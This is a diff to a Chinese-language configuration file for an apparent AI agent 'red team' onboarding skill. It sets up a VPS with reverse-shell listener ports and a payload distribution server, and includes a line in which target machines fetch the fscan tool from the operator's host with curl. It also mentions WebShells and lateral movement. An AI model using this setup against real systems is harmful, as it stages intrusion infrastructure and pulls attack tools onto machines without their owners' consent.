@@ -2,9 +2,16 @@
 name: redteam-setup
 description: 首次使用引导：引导提供 FOFA_KEY 与 VPS 登录方式、验证通道可用、给出降级口径（工具链由工具箱附件按需获取）
 whenToUse: 用户第一次使用红队模式时；或 redteam_preflight 报出 onboarding.incomplete / 有技能 broken 时；或用户说"环境没配好""工具装一下"
-role: plan
+role: assess
+phase: recon
 enabled: true
+caps: []
+asserts: []
 ---
+
+> **路径写法（v2）**：本机工具一律写 `{{bin:名字}}`，目录写 `{{dir:名字}}`，由 runner 从
+> `config.json` 解析；外置机（VPS/目标）的地址写 `{{REDTEAM_VPS_HOST}}` 这类令牌，由 `config.env` 注入。
+> 目标机上执行的路径（`/bin/sh`、`/etc/passwd`）保持原样，并在该行注明 `[target]`。
 
 # 首次使用引导（把环境一次配齐）
 
@@ -53,7 +60,7 @@ WebShell / 反弹 Shell / 横向移动 / 未授权利用）。原因：npm 的�
 - 一台**公网可达**的 Linux VPS（1 核 1G 够用），安全组放行：`22`（SSH）、`9000-9999`（反弹 Shell 监听段）、`9100`（载荷分发）；
 - 生成/放置 SSH 私钥到 `$DSH_HOME/redteam/toolkit/vps/id_rsa`，权限必须 `chmod 600`；
 - 确认连通：`ssh -i <私钥> <user>@<ip> 'echo ok'`；
-- **载荷分发服务**：VPS 上 `~/payload` 目录 + `python3 -m http.server 9100`（tmux 常驻），
+- **载荷分发服务**：VPS 上 `{{dir:payloads}}` 目录 + `python3 -m http.server 9100`（tmux 常驻），
   目标机可 `curl http://<ip>:9100/fscan` 直接拉工具。
 
 ## 三、配置完的验证（必须做完才算引导成功）
